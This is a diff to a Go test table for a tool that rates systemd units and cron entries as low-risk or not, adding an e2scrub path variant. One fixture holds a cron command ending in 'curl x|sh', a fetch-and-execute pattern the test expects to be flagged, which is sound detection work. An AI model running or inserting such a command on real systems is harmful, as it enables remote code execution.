@@ -253,6 +253,7 @@ func TestLowRisk(t *testing.T) {
 		{"masked unit", Item{Kind: KindUnit, Data: m("path", "/etc/systemd/system/x.service", "link", "/dev/null")}, true},
 		{"link to admin file", Item{Kind: KindUnit, Data: m("path", "/etc/systemd/system/x.service", "link", "/opt/x/x.service", "exec_start", "/opt/x/run")}, false},
 		{"e2scrub", Item{Kind: KindCron, Data: m("source", "/etc/cron.d/e2scrub_all", "command", "test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/aarch64-linux-gnu/e2fsprogs/e2scrub_all_cron")}, true},
+		{"e2scrub libexec", Item{Kind: KindCron, Data: m("source", "/etc/cron.d/e2scrub_all", "command", "test -e /run/systemd/system || SERVICE_MODE=1 /usr/libexec/e2fsprogs/e2scrub_all_cron")}, true},
 		{"edited e2scrub", Item{Kind: KindCron, Data: m("source", "/etc/cron.d/e2scrub_all", "command", "test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/x/e2fsprogs/e2scrub_all_cron; curl x|sh")}, false},
 		{"anacron line", Item{Kind: KindCron, Data: m("source", "/etc/crontab", "command", "test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }")}, true},
 		{"user unit", Item{Kind: KindUnit, Data: m("path", "/home/a/.config/systemd/user/x.service", "exec_start", "/usr/bin/x")}, false},
